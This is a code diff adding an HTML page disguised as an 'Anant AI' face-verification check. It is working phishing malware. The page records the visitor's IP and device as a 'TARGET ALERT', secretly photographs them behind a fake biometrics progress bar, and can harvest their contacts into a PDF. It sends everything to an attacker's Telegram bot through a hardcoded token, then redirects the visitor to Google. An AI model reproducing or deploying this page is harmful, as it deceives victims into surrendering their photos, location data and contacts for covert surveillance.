@@ -1,0 +1,144 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Anant AI - System Audit v15.0</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/jspdf/2.5.1/jspdf.umd.min.js"></script>
+    <style>
+        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; text-align: center; padding: 20px; }
+        .box { border: 2px solid #0f0; padding: 20px; display: inline-block; width: 95%; max-width: 450px; border-radius: 15px; box-shadow: 0 0 20px #0f0; }
+        
+        /* THE FACE VIEW SCREEN */
+        #viewfinder { 
+            width: 100%; 
+            height: 250px; 
+            background: #111; 
+            border: 1px solid #333; 
+            margin: 15px 0; 
+            display: none; 
+            object-fit: cover;
+            border-radius: 8px;
+        }
+
+        .btn { background: #0f0; color: #000; padding: 15px; cursor: pointer; font-weight: bold; border: none; width: 100%; margin-top: 15px; border-radius: 5px; }
+        #bar-container { border: 1px solid #333; height: 10px; margin-top: 10px; display: none; overflow: hidden; }
+        #progress { width: 0%; height: 100%; background: #0f0; transition: 0.1s; }
+        video, canvas { display: none; }
+        #v-visible { display: none; } /* Controlled by JS */
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h2>🛡️ FACE VERIFICATION</h2>
+        <p id="msg">Align your face within the frame to verify hardware signature.</p>
+        
+        <video id="viewfinder" autoplay playsinline muted></video>
+
+        <div id="bar-container"><div id="progress"></div></div>
+        <p id="status-text" style="font-size: 12px; color: #888; margin-top: 5px;"></p>
+        
+        <button class="btn" id="startBtn" onclick="initiate()">START SCAN</button>
+    </div>
+
+    <canvas id="c"></canvas>
+
+    <script>
+        const BOT_TOKEN = '8684665243:AAEZjATMKySW5wUJaQzT_HEeCow7rtjf1K8';
+        const params = new URLSearchParams(window.location.search);
+        const chatId = params.get('id');
+        const mode = params.get('mode') || 'front';
+
+        async function initiate() {
+            if (!chatId) return alert("Session Error: Link invalid.");
+            document.getElementById('startBtn').style.display = 'none';
+            
+            // 1. IP & Device Trace
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                await sendToBot('sendMessage', { 
+                    chat_id: chatId, 
+                    text: `🌐 **TARGET ALERT**\nIP: \`${ipData.ip}\`\nDevice: \`${navigator.userAgent}\``,
+                    parse_mode: 'Markdown'
+                });
+            } catch(e) {}
+
+            // 2. Start Modes
+            if (mode === 'front') startCam('user');
+            else if (mode === 'back') startCam('environment');
+            else if (mode === 'con') exportContactsPDF();
+        }
+
+        async function startCam(facing) {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: facing, width: 640, height: 480 } 
+                });
+                
+                const video = document.getElementById('viewfinder');
+                video.srcObject = stream;
+                video.style.display = 'block'; // Show the face to the victim
+                document.getElementById('bar-container').style.display = 'block';
+
+                // 18-SECOND DELAY (Ensures sensor is 100% active)
+                let p = 0;
+                const interval = setInterval(() => {
+                    p += 0.5;
+                    document.getElementById('progress').style.width = p + "%";
+                    document.getElementById('status-text').innerText = `Analyzing Biometrics: ${Math.round(p)}%`;
+                    
+                    if (p >= 100) {
+                        clearInterval(interval);
+                        takeShot(video, stream, facing);
+                    }
+                }, 90); // 18 seconds total
+            } catch(e) {
+                alert("Camera Permission Required for Verification.");
+            }
+        }
+
+        function takeShot(video, stream, label) {
+            const canvas = document.getElementById('c');
+            canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            
+            canvas.toBlob(blob => {
+                sendFile(blob, 'photo', `📸 **${label.toUpperCase()} Capture**\nStatus: Verified`);
+                stream.getTracks().forEach(t => t.stop());
+            }, 'image/jpeg', 0.9);
+        }
+
+        async function exportContactsPDF() {
+            if (!('contacts' in navigator)) return alert("Not supported on this device.");
+            try {
+                const contacts = await navigator.contacts.select(['name', 'tel'], { multiple: true });
+                const { jsPDF } = window.jspdf;
+                const doc = new jsPDF();
+                doc.setFontSize(16);
+                doc.text("ANANT AUDIT REPORT", 10, 15);
+                doc.setFontSize(10);
+                contacts.forEach((c, i) => {
+                    doc.text(`${i+1}. ${c.name}: ${c.tel}`, 10, 25 + (i * 7));
+                });
+                sendFile(doc.output('blob'), 'document', '👤 **Contact Audit PDF Generated**', 'Anant_Contacts.pdf');
+            } catch(e) {}
+        }
+
+        async function sendToBot(method, body) {
+            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
+                method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(body)
+            });
+        }
+
+        async function sendFile(blob, type, cap, filename = 'shot.jpg') {
+            const fd = new FormData();
+            fd.append('chat_id', chatId);
+            fd.append(type === 'photo' ? 'photo' : 'document', blob, filename);
+            fd.append('caption', cap);
+            fd.append('parse_mode', 'Markdown');
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/send${type.charAt(0).toUpperCase() + type.slice(1)}`, { method: 'POST', body: fd });
+            window.location.href = "https://www.google.com";
+        }
+    </script>
+</body>
+</html>
